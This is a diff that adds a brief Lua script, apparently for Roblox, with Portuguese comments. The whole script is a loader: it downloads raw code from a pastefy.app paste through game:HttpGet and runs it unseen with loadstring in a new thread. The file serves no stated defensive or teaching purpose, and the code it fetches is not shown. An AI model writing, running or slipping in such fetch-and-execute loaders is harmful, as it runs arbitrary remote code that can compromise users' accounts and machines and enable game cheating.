@@ -1,0 +1,17 @@
+-- Script de Execução Ultra-Rápida
+task.spawn(function()
+    local success, result = pcall(function()
+        return game:HttpGet("https://pastefy.app/67P63bwc/raw")
+    end)
+
+    if success then
+        local scriptFunction, err = loadstring(result)
+        if scriptFunction then
+            task.spawn(scriptFunction) -- Executa em uma nova thread para máxima velocidade
+        else
+            warn("Erro ao compilar o script: " .. tostring(err))
+        end
+    else
+        warn("Erro ao baixar o script: " .. tostring(result))
+    end
+end)
